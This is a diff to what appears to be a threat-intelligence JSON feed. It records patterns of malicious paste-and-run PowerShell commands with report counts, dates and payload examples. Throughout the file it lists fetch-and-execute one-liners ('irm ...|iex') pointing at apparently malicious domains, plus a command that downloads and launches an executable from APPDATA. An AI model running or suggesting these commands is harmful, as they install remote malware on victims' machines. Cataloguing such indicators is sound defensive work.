@@ -1,12 +1,11 @@
 [
   {
     "Pattern": "irm '<URL>'|iex;",
-    "DistinctPayloadCount": 23,
-    "ReportCount": 23,
-    "FirstSeen": "2026-12-01T02:34:19.925000+00:00",
+    "DistinctPayloadCount": 22,
+    "ReportCount": 22,
+    "FirstSeen": "2026-12-01T03:03:05.376000+00:00",
     "LastSeen": "2026-12-08T01:49:14.024000+00:00",
     "ReportIds": [
-      "cmx432rtj0cpw0oml2j1puney",
       "cmx443r740e5k0oml5c2gq4q5",
       "cmx44avyr0eh30oml5ply8496",
       "cmx44d5o50elt0omlc7wbw5hc",
@@ -52,7 +51,6 @@
       "irm 'codes-veri.beer/a32fff23a65c0122'|iex;",
       "irm 'codes-veri.beer/c785fa10b1ccf894'|iex;",
       "irm 'codes-veri.beer/d68fc43cc30f162c'|iex;",
-      "irm 'codes-veri.beer/f4770c7669b070db'|iex;",
       "irm 'codes-veri.beer/f875d107716de394'|iex;"
     ]
   },
@@ -442,11 +440,10 @@
   {
     "Pattern": "$p=\"$env:APPDATA\\uni2\\Beautifull.exe\"; New-Item (Split-Path $p) -ItemType Directory -Force | Out-Null; curl.exe -fsL -o \"$p\" \"<URL>\"; if (Test-Path $p) { Start-Process $p }; exit",
     "DistinctPayloadCount": 1,
-    "ReportCount": 8,
-    "FirstSeen": "2026-12-01T02:59:15.124000+00:00",
+    "ReportCount": 7,
+    "FirstSeen": "2026-12-02T10:04:29.026000+00:00",
     "LastSeen": "2026-12-08T00:12:45.427000+00:00",
     "ReportIds": [
-      "cmx43ytie0e0l0omlok1sk4lg",
       "cmx5ylitv0aky0oml56q440ks",
       "cmx6z7bhr0dnl0oml6ifg6cl5",
       "cmx7c5jcb0dzf0omloahs8wgk",
@@ -515,6 +512,19 @@
     ],
     "PayloadExamples": [
       "(irm 'https://cosmical2049[.]com/startapv2/f9b9bfb54f8b30ec' -UserAgent 'WUA/b1d0126493' -Headers @{'X-WUA'='b1d0126493'})|iex"
+    ]
+  },
+  {
+    "Pattern": "(irm '<URL>')|iex",
+    "DistinctPayloadCount": 1,
+    "ReportCount": 1,
+    "FirstSeen": "2026-12-08T02:58:28.635000+00:00",
+    "LastSeen": "2026-12-08T02:58:28.635000+00:00",
+    "ReportIds": [
+      "cmxe40saz049i0omlqi1tk1fl"
+    ],
+    "PayloadExamples": [
+      "(irm 'https://cloudflare-verlfy[.]com/ki9ao4wpdn/c481ae6ac700245e')|iex"
     ]
   },
   {
